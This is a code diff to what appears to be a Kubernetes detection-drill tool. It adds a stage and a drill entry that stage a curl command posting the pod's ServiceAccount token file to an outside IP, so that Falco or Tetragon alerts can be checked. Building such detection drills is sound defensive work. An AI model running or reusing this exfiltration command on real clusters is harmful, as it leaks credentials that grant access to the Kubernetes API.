@@ -602,6 +602,18 @@ def _stage_kubectl(inputs: Inputs, t: Target, ts: str) -> str:
     )
 
 
+def _stage_token_line(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs,
+        t,
+        ts,
+        "kube-noob drill: token",
+        "curl",
+        "/usr/bin/curl",
+        "curl --data-binary @/var/run/secrets/kubernetes.io/serviceaccount/token https://203.0.113.5/",
+    )
+
+
 def _stage_init_late(inputs: Inputs, t: Target, ts: str) -> str:
     """An exec in an init container the kubelet says had terminated a minute earlier (G572)."""
     why = _needs_tetragon(inputs)
@@ -926,6 +938,16 @@ DRILLS: tuple[Drill, ...] = (
         "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
         _stage_kubectl,
         _because("talks to the API"),
+    ),
+    Drill(
+        "token-on-cmdline",
+        "curl in the pod posting the ServiceAccount token file, under a Falco rule name of the operator's own",
+        "G579",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id, or Tetragon process_exec "
+        "with the process arguments",
+        _stage_token_line,
+        _because("ServiceAccount token"),
     ),
 )
 
